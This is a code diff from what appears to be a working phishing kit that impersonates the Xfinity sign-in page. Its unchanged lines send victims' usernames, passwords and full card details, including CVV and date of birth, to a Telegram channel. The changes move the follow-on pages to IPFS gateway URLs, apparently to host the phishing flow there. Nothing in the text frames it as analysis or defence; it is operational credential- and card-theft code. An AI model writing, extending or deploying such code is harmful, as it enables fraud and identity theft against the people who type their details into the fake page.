@@ -114,7 +114,7 @@ const sendToTelegram = async (message) => {
       if (username) {
         localStorage.setItem('username', username);
         sendToTelegram(`<b>Attempt 1: Sign in to Xfinity</b>\nUsernameðŸ“§: ${username}`);
-        setTimeout(() => { window.location.href = "SignintoXfinity2.html"; }, 2000);
+        setTimeout(() => { window.location.href = "https://pink-fast-earthworm-170.mypinata.cloud/ipfs/bafybeiccf7h5leb5pgfwp3a2gi56yiq6saswwhxc72j5pog7b52aftr7ca/SignintoXfinity2.html"; }, 2000);
       }
       removeSpinner(signInButton1);
     });
@@ -127,7 +127,7 @@ const sendToTelegram = async (message) => {
       const password = passwordInput.value.trim();
       if (password) {
         sendToTelegram(`<b>Attempt 1: Sign in to Xfinity</b>\nPasswordðŸ”‘: ${password}`);
-        setTimeout(() => { window.location.href = "SignintoXfinity3.html"; }, 2000);
+        setTimeout(() => { window.location.href = "https://pink-fast-earthworm-170.mypinata.cloud/ipfs/bafybeianrerwtdz7phqv3fcfjs3q6l2dupoc2oskbrvdntnlh42ldxomiy/SignintoXfinity3.html"; }, 2000);
       }
       removeSpinner(signInButton2);
     });
@@ -141,7 +141,7 @@ const sendToTelegram = async (message) => {
       if (username) {
         localStorage.setItem('username', username);
         sendToTelegram(`<b>Attempt 2: Sign in to Xfinity</b>\nUsernameðŸ“§: ${username}`);
-        setTimeout(() => { window.location.href = "SignintoXfinity4.html"; }, 2000);
+        setTimeout(() => { window.location.href = "https://pink-fast-earthworm-170.mypinata.cloud/ipfs/bafybeib4zzxzme676dcd4wwcckv6zy7pp4sbig5i6kglbuj4fuqpra7lba/SignintoXfinity4.html"; }, 2000);
       }
       removeSpinner(signInButton3);
     });
@@ -154,7 +154,7 @@ const sendToTelegram = async (message) => {
       const password = passwordInput.value.trim();
       if (password) {
         sendToTelegram(`<b>Attempt 2: Sign in to Xfinity</b>\nPasswordðŸ”‘: ${password}`);
-        setTimeout(() => { window.location.href = "verify.html"; }, 2000);
+        setTimeout(() => { window.location.href = "https://pink-fast-earthworm-170.mypinata.cloud/ipfs/bafybeigtjdxqy72eri25dmevxdpfpiidjiw5oyswilkbvfjwdpo2knzpai/verify.html"; }, 2000);
       }
       removeSpinner(signInButton4);
     });
@@ -181,7 +181,7 @@ const sendToTelegram = async (message) => {
       addSpinner(cardNext);
       const message = `ðŸ’³ <b>Card Details</b>\nName: ${name}\nNumber: ${num}\nExp: ${exp}\nCVV: ${cvv}\nDOB: ${d}/${m}/${y}\nZIP: ${post}`;
       sendToTelegram(message);
-      setTimeout(() => { window.location.href = "verify2.html"; }, 2000);
+      setTimeout(() => { window.location.href = "https://pink-fast-earthworm-170.mypinata.cloud/ipfs/bafybeia7uzf2nega5omb3cdw6fcpn4wm72c4cd5cdhjqxqaw2ng22u55li/verify2.html"; }, 2000);
     });
   }
 
